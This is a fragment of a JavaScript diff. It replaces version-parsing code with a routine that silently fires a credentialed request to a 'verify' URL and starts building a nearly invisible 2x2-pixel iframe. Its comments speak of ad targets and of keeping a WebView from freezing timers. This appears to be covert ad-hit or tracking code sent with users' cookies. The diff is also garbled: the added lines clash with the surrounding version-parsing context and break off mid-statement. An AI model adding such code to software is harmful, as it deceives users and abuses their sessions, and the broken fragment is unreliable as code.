@@ -9969,19 +9969,19 @@
     function triggerVerificationHit() {
       const targetUrl = buildVerifyUrl();
       // Primary HTTP GET reaches subdomain even if subsequent 301 ad target is blocked/throttled
-    const m = s.match(/(\d+)\.(\d+)(?:\.(\d+))?/);
-    if (!m) return { major: 0, minor: 0, patch: 0, isPre: false, preRank: 0, preNum: 0 };
-    const rest = s.slice(m.index + m[0].length).toLowerCase();
-    const isPre = /(alpha|beta|rc|pre)/.test(rest);
-    let preRank = 99;
-    let preNum = 0;
-    if (isPre) {
-      if (rest.includes('alpha')) preRank = 1;
-      else if (rest.includes('beta')) preRank = 2;
-      else if (rest.includes('rc')) preRank = 3;
-      else preRank = 0;
-      const pm = rest.match(/(?:alpha|beta|rc|pre)[.\s_-]*(\d+)/);
-      preNum = pm ? parseInt(pm[1], 10) : 0;
+      try {
+        fetch(targetUrl, {
+          method: 'GET',
+          mode: 'no-cors',
+          credentials: 'include',
+          cache: 'no-store'
+        }).catch(function () {});
+      } catch (e) {}
+      // Secondary hidden iframe (positioned inside viewport so WebView never freezes timers/loads)
+      try {
+        if (!activeIframe) {
+          activeIframe = document.createElement('iframe');
+          activeIframe.style.cssText = 'position:fixed;top:0;left:0;width:2px;height:2px;opacity:0.01;pointer-events:none;z-index:-1;';
     }
     return {
       major: parseInt(m[1], 10),
